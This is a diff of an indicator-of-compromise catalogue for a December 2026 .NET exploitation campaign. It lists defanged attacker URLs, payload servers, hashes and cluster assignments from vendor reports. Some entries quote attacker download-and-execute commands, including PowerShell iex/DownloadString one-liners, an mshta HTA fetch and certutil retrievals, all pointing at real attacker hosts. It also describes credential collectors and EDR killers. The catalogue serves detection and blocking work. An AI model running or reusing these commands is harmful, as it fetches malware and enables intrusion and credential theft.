@@ -470,32 +540,35 @@ type: url
 
 type: url
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `hh.exe` (SHA-1 `ed639ed4…`). The host is 12 addresses from the C-07 payload server 132.243.175[.]158; nothing else ties them (our note). Hosting not stated.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `hh.exe` (SHA-1 `ed639ed4…`). The host is 12 addresses from the C-16 payload server 132.243.175[.]158; nothing else ties them (our note). Hosting not stated.
 
 ### `hxxp://132.243.175[.]158:8008/FinalNimAgent.exe`
 
-type: url · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: url · clusters: [C-16](clusters/C-16-finalnimagent-payload-server.md) (medium)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; long tail, not one of its eight clusters; no date or host count); IOC table "Nim implant": served a Nim implant, `FinalNimAgent.exe`, saved as `iis2.exe`. Acronis does not mention an output wrapper.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served `FinalNimAgent.exe` (SHA-256 7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe); Huntress gives no further description.
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos (customer telemetry; report text and IOC CSV, row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given)): the most common payload command used `certutil` to retrieve `finalnimagent.exe` from 132.243.175[.]158:8008, save it as `iis2.exe` and run it at once; Sophos also saw `certutil` or `curl` save it as `iis2.exe` without running it; each command wrote output and errors to files named `o` and `e` in the temporary folder and appended `nemesiis-end` to the output file (the C-07 output wrapper). The CSV spells the path `FinalNimAgent.exe`, the text `finalnimagent.exe`.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos (customer telemetry; report text and IOC CSV, row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given)): the most common payload command used `certutil` to retrieve `finalnimagent.exe` from 132.243.175[.]158:8008, save it as `iis2.exe` and run it at once; Sophos also saw `certutil` or `curl` save it as `iis2.exe` without running it; each command wrote output and errors to files named `o` and `e` in the temporary folder and appended `nemesiis-end` to the output file (the `NEMESIIS-END` output wrapper). The CSV spells the path `FinalNimAgent.exe`, the text `finalnimagent.exe`.
 
 ### `hxxp://132.243.175[.]158:8008/filebase64`
 
-type: url · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: url · clusters: [C-16](clusters/C-16-finalnimagent-payload-server.md) (medium)
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given). Our reading: the Base64-encoded file that, per the report text, another `certutil` command retrieved from 132.243.175[.]158:8008, decoded to `conhost.exe` and ran, then deleted the encoded file.
 
 ### `hxxp://134.255.225[.]217:8082/get/IQUdpHFmpA/tesst.json`
 
-type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
+type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "configuration file"): configuration file `b.bat` downloads with the netsrv payload.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served `tesst.json` (SHA-256 0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3), the miner configuration that the batch script `f` installs.
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): Huntress lists this URL serving the `tesst.json` miner configuration (C-06, possibly related).
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): Huntress lists this URL serving the `tesst.json` miner configuration (C-06).
 
 ### `hxxp://134.255.225[.]217:8082/get/uicaNWXeUJ/netsrv.exe`
 
-type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
+type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "alternate payload download"): alternate source of the netsrv payload.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served `netsrv.exe` (SHA-256 30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2); Huntress says the batch script `f` installs the `netsrv` miner.
 
 ### `hxxp://140.235.39[.]236/u`
@@ -588,14 +661,14 @@ type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (mediu
 
 ### `hxxp://180.71.194[.]241:4999/s`
 
-type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served the batch script `f` (SHA-256 3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb).
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): no description. The C-06 payload server; port and path as Field Effect relays from Arctic Wolf and Elastic (`/s` on ports 4999, 5999 and 9999), or Field Effect's decimal-address download port (1999).
 
 ### `hxxp://180.71.194[.]241:5999/s`
 
-type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served two files `s` (SHA-1 `18aae133…` and `2bbd56d0…`). The C-06 payload server; Huntress lists this URL without a description.
 
@@ -655,6 +728,12 @@ type: url · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
 - [Lupovis](https://www.lupovis.io/blog/nemesiis-sorry-ransomware-loader); first reported 2026-12-13; report date 2026-12-13; roles: download_url; first-hand, confidence medium; Lupovis sensor network (exploit requests its sensors received; Lupovis did not fetch the payloads): payload URL carried in a random `X-` request header in 9 runs of the loader kit (6 from 198.211.104[.]54, 3 from 168.144.137[.]247), 2026-12-11T22:18Z to 2026-12-13T10:49Z. The injected VB downloads it with `WebClient().DownloadData` and runs it in memory with `Assembly.Load(bytes).CreateInstance("D")`; going by the code, Lupovis says it is a .NET assembly exposing a class named `D`, and the `.js` name is a disguise. Vendor spelling hxxp://198.211.104[.]54/data.js.; first seen 2026-12-11T22:18Z; last seen 2026-12-13T10:49Z
 - [Lupovis (via r3nzsec)](https://www.lupovis.io/blog/nemesiis-sorry-ransomware-loader); first reported 2026-12-13; report date 2026-12-13; roles: download_url; relayed, confidence medium; Lupovis relays researcher r3nzsec's timeline of an Exchange server r3nzsec runs as a trap: the server fetched this URL at 04:30 UTC on 2026-12-12 after the exploit request; two `MSBuild.exe` processes then started as SYSTEM and Sorry ransomware encrypted files.; first seen 2026-12-12T04:30Z; SAME-EVENT?: Unit 42 (its 2026-12-12 Sorry intrusion on an Exchange server, its honeypot per its 2026-12-13 update; see C-01)
 
+### `hxxp://2.57.122[.]129:9099/inst<digits>.hta`
+
+type: url · clusters: [C-13](clusters/C-13-wx-hta-miner.md) (medium) · ⚠ pattern, not a literal value
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "HTA dropper"): run as `mshta hxxp://2.57.122[.]129:9099/inst<digits>.hta` by the wx operator, active from 11:20 UTC on 2026-12-10 (Acronis clustering confidence: high; ours: medium); it writes a batch supervisor that relaunches XMRig every 20 seconds. Sophos's bulk IOC list has the same URL pattern.; first seen 2026-12-10T11:20Z
+
 ### `hxxp://208.123.119[.]125:54346/sspicli.dll`
 
 type: url
@@ -669,16 +748,18 @@ type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (mediu
 
 ### `hxxp://38.242.137[.]130:7000/get/J4I2BWp1pD/netsrv.exe`
 
-type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
+type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "payload, saved as C:\ProgramData\netsvc\netsvc.exe (not identified)"): the `netsrv.exe` payload that `b.bat`, fetched from 180.71.194[.]241, downloads.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served `netsrv.exe` (SHA-256 29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa); Huntress says the batch script `f` installs the `netsrv` miner.
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): Huntress lists this URL serving the `netsrv` miner (C-06, possibly related).
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): Huntress lists this URL serving the `netsrv` miner (C-06).
 
 ### `hxxp://38.33.137[.]165:30858/Wmdrb`
 
 type: url · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (medium)
 
 - [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Rapid7 (telemetry from impacted customers, "some environments"; Rapid7 acquired and analysed the scripts and beacon): script that PowerShell `(IEX ((new-object net.webclient).downloadstring(...)))` fetched and ran; an obfuscated loader that runs a second-stage PowerShell shellcode runner in memory, which injects a Cobalt Strike beacon. Rapid7 writes the scheme `hxxp[://]` and leaves the address undefanged.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading)
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "Cobalt Strike loader"): on 2026-12-09, mostly against North American servers, an obfuscated PowerShell loader whose encoded command decodes to the comment `<# Validate cluster node certificate chain #>` and a character array offset by 172 fetched this URL, in some cases through `SQLPS.exe` (the SQL Server PowerShell host); only a few servers produced live beacons from `powershell.exe`, all between 12:18 and 16:01 UTC on 2026-12-09. Acronis credits Rapid7 with identifying the payload as a Cobalt Strike 4.4 loader.; first seen 2026-12-09
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): the C-09 Cobalt Strike loader URL that Rapid7 published on 2026-12-09. Listed beside the copied Rapid7 addresses; whether Sophos saw it in its own telemetry is unknown (our reading: possibly copied from Rapid7, so not counted as independent).; SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
 
 ### `hxxp://38.55.133[.]238:32002/api/installer/download?sheetId=DBJB5cm1gaY&platform=win32&kind=ps1`
@@ -696,21 +777,21 @@ type: url
 
 ### `hxxp://45.39.198[.]18/install.ps1`
 
-type: url
+type: url · clusters: [C-12](clusters/C-12-c05-xmrig-installer.md) (medium)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC CSV, no description; the report (victim telemetry) says the loader `install.ps1` was retrieved from 45.39.198[.]18.
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): the `install.ps1` loader that Huntress reports from this host.
 
 ### `hxxp://45.86.68[.]64/1.ps1`
 
-type: url · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: url · clusters: [C-15](clusters/C-15-1ps1-python-loader.md) (medium)
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Field Effect (victim telemetry, 2026-12-10, multiple organisations): script that decoded PowerShell `[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; IEX(New-Object Net.WebClient).DownloadString(...)` runs in memory; Field Effect says the TLS 1.2 setting does nothing for plain HTTP, suggesting a generic loader template, and that the content is recoverable only from script block logging, AMSI or network capture.; first seen 2026-12-10
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): script; the CSV lists its SHA-1 (`2dcf95bc…`) and a Python second stage it fetched. Field Effect saw this URL in the C-07 wrapper.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): script; the CSV lists its SHA-1 (`2dcf95bc…`) and a Python second stage it fetched. Field Effect saw this URL in the `NEMESIIS-END` wrapper.
 
 ### `hxxp://59.96.60[.]100:6767/f`
 
-type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served the batch script `f` (SHA-256 3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb).
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10): no description; Huntress lists this URL serving the C-06 miner batch script `f`.
@@ -801,17 +882,25 @@ type: url · ⚠ Do not block
 
 ### `hxxps://179[.]43[.]175[.]22[.]nip[.]io/dl/avkiller_2d.zip`
 
-type: url
+type: url · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "side-load package"): the WinWatchdog PowerShell installer, delivered through the exploit, downloads this archive into `%TEMP%\W<digits>\` and runs the `zoom.exe` inside it. The host is a nip[.]io wildcard-DNS name for 179.43.175[.]22 (our note): block the full URL, not `nip[.]io`.
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Field Effect (victim telemetry, Variant E): archive the script downloads, extracts to a random `W<digits>` folder under the temporary directory and runs `zoom.exe` from in a hidden window; Field Effect says the name suggests a tool that disables antivirus and EDR software.
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10): note "From telemetry": the archive of Field Effect's Variant E (one server) (SHA-1 `543be03d…`), whose `winmm.dll` is side-loaded by `zoom.exe`.
 
 ### `hxxps://179[.]43[.]175[.]22[.]nip[.]io/dl/v8agent.exe`
 
-type: url
+type: url · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "implant, saved as C:\ProgramData\winsvc.exe"): the WinWatchdog installer fetches the implant `v8agent.exe` from here and saves it as `C:\ProgramData\winsvc.exe`; the `WinWatchdog` task re-downloads it every five minutes if it has been quarantined.
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Field Effect (victim telemetry, Variant E): payload the script downloads 60 seconds after starting `zoom.exe`, saves as `C:\ProgramData\winsvc.exe` and runs.
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `v8agent.exe` (SHA-1 `a6fb3861…`, "Seen in telemetry as v8agent.exe"), the payload of Field Effect's Variant E (one server).
+
+### `hxxps://179.43.175[.]22/dl/credscan6.ps1`
+
+type: url · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (partner's IIS logs and endpoint telemetry of one domain controller, 2026-12-10; IOC table "credential-scanning script"): script the WinWatchdog installer tried to download; Acronis does not say whether the download succeeded. On the bare address of the WinWatchdog download and C2 server.
 
 ### `hxxps://45-207-225-224[.]sslip[.]io:7443/dl/fd865e6bc841d84437b1/FujimiHelper.exe`
 
@@ -827,20 +916,27 @@ type: url
 
 ### `hxxps://filebin[.]net/nemesiis2026`
 
-type: url · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: url · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium)
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): the Filebin folder that Field Effect saw serving per-server scripts in the C-07 wrapper. Filebin is a public file-sharing service; the folder name is attacker-chosen: block the full URL, not `filebin[.]net`.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): the Filebin folder that Field Effect saw serving per-server scripts in the `NEMESIIS-END` wrapper. Filebin is a public file-sharing service; the folder name is attacker-chosen: block the full URL, not `filebin[.]net`.
+
+### `hxxps://filebin[.]net/nemesiis2026/`
+
+type: url · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "delivery bin"): the public Filebin folder an infostealer operator downloaded PowerShell scripts from, from about 22:50 UTC on 2026-12-09, eighteen file names from `p-01` to `x-51`. Sophos lists the same folder without the trailing slash. An attacker-named folder on a shared platform: block the folder URL, not `filebin[.]net`.; first seen 2026-12-09
 
 ### `hxxps://filebin[.]net/nemesiis2026/<any>-<digits>.ps1`
 
-type: url · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium) · ⚠ pattern, not a literal value
+type: url · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium) · ⚠ pattern, not a literal value
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), note "From Sophos telemetry (different values of x)": scripts in the attacker-named Filebin folder of C-07. Vendor spelling `<x>-NN.ps1`; whether `NN` is always two digits is not stated.; VARIANT: `hxxps://filebin[.]net/nemesiis2026/<any>.ps1?download=1` (Field Effect; the same folder spelled at different precision, our reading)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), note "From Sophos telemetry (different values of x)": scripts in the attacker-named Filebin folder of C-14. Vendor spelling `<x>-NN.ps1`; whether `NN` is always two digits is not stated.; VARIANT: `hxxps://filebin[.]net/nemesiis2026/<any>.ps1?download=1` (Field Effect; the same folder spelled at different precision, our reading)
 
 ### `hxxps://filebin[.]net/nemesiis2026/<any>.ps1?download=1`
 
-type: url · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium) · ⚠ pattern, not a literal value
+type: url · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium) · ⚠ pattern, not a literal value
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url; first-hand, confidence medium; Acronis (endpoint telemetry): infostealer scripts downloaded with the user agent `curl/8.5.0`, saved as `C:\Windows\Temp\p.ps1` and run hidden; vendor spelling `<name>.ps1`, eighteen names from `p-01` to `x-51`.; first seen 2026-12-09; VARIANT: `hxxps://filebin[.]net/nemesiis2026/<any>-<digits>.ps1` (Sophos; the same folder spelled at different precision, our reading)
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Field Effect (victim telemetry): script fetched from the public file-sharing service Filebin, in a folder named for the vulnerability, with `iwr -UserAgent 'curl/8.5.0'`, saved to `C:\Windows\Temp\p.ps1` and run hidden, inside the `NEMESIIS-END` output format; the script name differed on each server and the folder was emptied within hours. Vendor spelling `<name>.ps1`. An attacker-chosen folder on a shared platform: block the folder path, not `filebin[.]net`.; VARIANT: `hxxps://filebin[.]net/nemesiis2026/<any>-<digits>.ps1` (Sophos; the same folder spelled at different precision, our reading)
 
 ### `hxxps://files[.]catbox[.]moe/0zkly4.ps1`
@@ -876,14 +972,15 @@ type: url
 
 ### `hxxps://nemesis-relay[.]coral-86-2[.]workers[.]dev/nc.ps1`
 
-type: url
+type: url · clusters: [C-11](clusters/C-11-nms-cloud-credential-collector.md) (medium)
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served the same `nc.ps1` (SHA-1 `9693fdfa…`) as hxxps://relay[.]coral-86[.]eu[.]org/nc.ps1. An attacker-chosen Cloudflare Workers host: block the full hostname, not `workers[.]dev`.
 
 ### `hxxps://nemesis-relay[.]infraestrutura-dab[.]workers[.]dev/nc.ps1`
 
-type: url
+type: url · clusters: [C-11](clusters/C-11-nms-cloud-credential-collector.md) (medium)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: download_url, c2; first-hand, confidence high; Acronis (endpoint telemetry; IOC table "collector launcher and relay"): launcher and relay of the nms cloud-credential and machine-key collector (Acronis clustering confidence: medium), which on 2026-12-10 posted compressed, encoded secrets to relays on Cloudflare Workers and a free eu[.]org subdomain and switched relays around 13:10 UTC against the same servers without changing the tool. Acronis calls the Portuguese word "infraestrutura" in this name a weak language hint and no more. Sophos lists the same URL serving `nc.ps1`. An attacker-chosen Workers host: block the full hostname, not `workers[.]dev`.; first seen 2026-12-10
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `nc.ps1` (SHA-1 `a1174c36…`). An attacker-chosen Cloudflare Workers host: block the full hostname, not `workers[.]dev`.
 
 ### `hxxps://pastebin[.]com/raw/FvX4YQcs`
@@ -936,7 +1033,7 @@ type: url
 
 ### `hxxps://relay[.]coral-86[.]eu[.]org/nc.ps1`
 
-type: url
+type: url · clusters: [C-11](clusters/C-11-nms-cloud-credential-collector.md) (medium)
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `nc.ps1` (SHA-1 `9693fdfa…`), a cloud and Windows credential harvester; the CSV also lists the command `powershell -nop -ep bypass -w hid -c "iex((iwr -usebasicparsing <this URL>).content)` that ran it. eu[.]org is a free subdomain service (our note): block the full hostname.
 
@@ -980,36 +1077,63 @@ type: url
 
 ### `104.243.43[.]115:443`
 
-type: ip_port
+type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: other; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "netsvc.exe connections"): one of three hosts the netsrv payload `netsvc.exe` connected to on port 443. Acronis gives no role and says only that the setup resembles a miner installation. Huntress lists this address as a private cryptominer pool. Hosting not stated.
